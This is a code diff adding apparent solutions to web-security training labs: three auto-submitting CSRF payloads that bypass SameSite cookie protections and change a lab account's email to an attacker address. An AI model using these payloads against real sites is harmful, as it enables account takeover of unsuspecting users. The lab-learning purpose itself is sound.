@@ -1,0 +1,44 @@
+
+<!-- Bypassing SameSite Lax restrictions using GET requests -->
+ <!-- Using GET in the form method so that browser includes the cookie set with Lax -->
+  <!-- Overriding to Post with hidden _method element  -->
+<form action="https://0ac8002803fa6f3a83ea101200b20072.web-security-academy.net/my-account/change-email" method="GET">
+    <input type="hidden" name="_method" value="POST">
+    <input type="hidden" name="email" value="eviluser@hacker.net">
+</form>
+
+
+<script>
+    document.forms[0].submit();
+</script>
+
+
+
+<!-- Bypassing SameSite restrictions using on-site gadgets -->
+<script>
+    // Using client side redirects
+  window.location = 'https://0a5200e204ed6068821792e100980089.web-security-academy.net/post/comment/confirmation?postId=4../../../my-account/change-email?email=eviluser%40gmail.com%26submit=1'
+</script>
+
+
+
+<!-- Bypassing SameSite Lax restrictions with newly issued cookies -->
+
+
+<form action="https://0aee005703b9cdf980c6c17200f10002.web-security-academy.net/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="userispwned@evil.com" />
+    <input type="submit" value="Submit request" />
+</form>
+
+<script>
+    
+    window.onclick = () => {
+        window.open("https://0aee005703b9cdf980c6c17200f10002.web-security-academy.net/social-login");
+
+        setTimeout(()=>{
+                document.forms[0].submit();
+        }, 5000);
+
+    }
+
+</script>
